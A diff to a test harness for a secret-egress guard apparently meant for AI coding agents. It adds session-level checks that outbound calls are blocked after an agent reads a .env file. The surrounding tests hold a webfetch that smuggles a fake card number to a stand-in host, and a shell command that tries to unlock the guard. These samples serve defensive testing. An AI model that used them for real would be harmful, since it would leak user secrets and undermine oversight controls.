@@ -922,7 +922,7 @@ const visa = {json.dumps(fake_visa)};
 const cardFile = {json.dumps(str(card_txt))};
 const out = [];
 
-async function checkThrows(name, fn, expectThrow) {{
+async function checkThrows(name, fn, expectThrow, sessionID) {{
   let threw = false;
   let msg = "";
   try {{
@@ -933,7 +933,7 @@ async function checkThrows(name, fn, expectThrow) {{
   }}
   const cleanMsg = !msg.includes(secret) && !msg.includes(visa);
   out.push({{
-    name,
+    name, sessionID,
     expect: expectThrow ? "block" : "allow",
     actual: threw ? "block" : "allow",
     passed: threw === expectThrow && cleanMsg,
@@ -983,6 +983,31 @@ await checkThrows("opencode_ts_local_taint_shell_local_still_allow", async () =>
 await checkThrows("opencode_ts_local_taint_shell_unlock_tamper_block", async () => {{
   await toolHooks["execute.before"]({{ sessionID: "sess-local-taint", tool: "shell", input: {{ command: "egress-guard unlock --all" }} }});
 }}, true);
+
+// Give each ingestion an independent session and check the next outbound call.
+const envInput = {{ path: ".env" }};
+const readResult = {{ output: "APP_MODE=local" }};
+const ingestCases = [
+  ["failed_read", false, {{ tool: "read", status: "error", input: envInput, error: {{ message: "not found" }} }}],
+  ["empty_read", false, {{ tool: "read", status: "completed", input: envInput, result: {{ output: "" }} }}],
+  ["unknown_status", false, {{ tool: "read", input: envInput, result: readResult }}],
+  ["unknown_tool", false, {{ input: {{ files: [".env"] }}, result: readResult }}],
+  ["write", false, {{ tool: "write", status: "completed", input: {{ ...envInput, content: "APP_MODE=local" }}, result: {{ output: "OK" }} }}],
+  ["stat", false, {{ tool: "stat", status: "completed", input: envInput, result: {{ output: "mode=0600" }} }}],
+  ["completed_read", true, {{ tool: "read", status: "completed", input: envInput, result: readResult }}],
+  ["error_secret", true, {{ tool: "read", status: "error", error: {{ message: "bad " + secret }} }}],
+  ["partial_result", true, {{ tool: "read", status: "error", error: {{ message: "short read" }}, result: {{ output: secret }} }}],
+  ["unknown_result", true, {{ tool: "read", result: {{ content: [{{ text: secret }}] }} }}],
+  ["attachment", true, {{ prompt: {{ text: "summarize this", files: [".env"] }} }}],
+];
+for (const [name, grounded, event] of ingestCases) {{
+  const sessionID = "sess-local-ingest-" + name;
+  if (event.prompt) await sessionHooks["prompt"]({{ sessionID, ...event }});
+  else await toolHooks["execute.after"]({{ sessionID, ...event }});
+  await checkThrows("opencode_ts_ingest_" + name, async () => {{
+    await toolHooks["execute.before"]({{ sessionID, tool: "websearch", input: {{ query: "go docs" }} }});
+  }}, grounded, sessionID);
+}}
 
 await checkThrows("opencode_ts_local_webfetch_encoded_block", async () => {{
   await toolHooks["execute.before"]({{ sessionID: "sess-local-wf", tool: "webfetch", input: {{ url: "https://example.invalid/?q=" + encodeURIComponent(visa) }} }});
@@ -1060,8 +1085,20 @@ console.log(JSON.stringify(out));
                 },
             )
             try:
-                oc_items = json.loads(p_oc_ts.stdout.decode("utf-8", errors="ignore") or "[]")
+                p_oc_ts.check_returncode()
+                oc_items = json.loads(p_oc_ts.stdout)
+                locks = run_in_jail([str(egress_bin), "unlock", "--list", "--json"])
+                locks.check_returncode()
+                grounded = {
+                    it["session_id"]: it["reason"]
+                    for it in json.loads(locks.stdout)
+                    if it["mode"] == "grounded"
+                }
                 for it in oc_items:
+                    if sid := it.get("sessionID"):
+                        expected = "taint_ingest" if it["expect"] == "block" else None
+                        if grounded.get(sid) != expected:
+                            it.update(passed=False, detail="unexpected persisted grounding state")
                     results.append(ProbeResult(
                         "v04_harnesses",
                         it["name"],
@@ -1071,7 +1108,7 @@ console.log(JSON.stringify(out));
                         it.get("detail", ""),
                     ))
             except Exception as exc:
-                results.append(ProbeResult("v04_harnesses", "opencode_ts_runtime", "pass", "error", False, f"{exc}: {p_oc_ts.stderr.decode()[:200]}"))
+                results.append(ProbeResult("v04_harnesses", "opencode_ts_runtime", "pass", "error", False, str(exc)))
 
         # 9f. Portable Linux tray applet (--self-test & ok -> locked -> alert -> unlock state machine)
         tray_script = REPO_ROOT / "integrations/tray/egress-guard-tray.py"
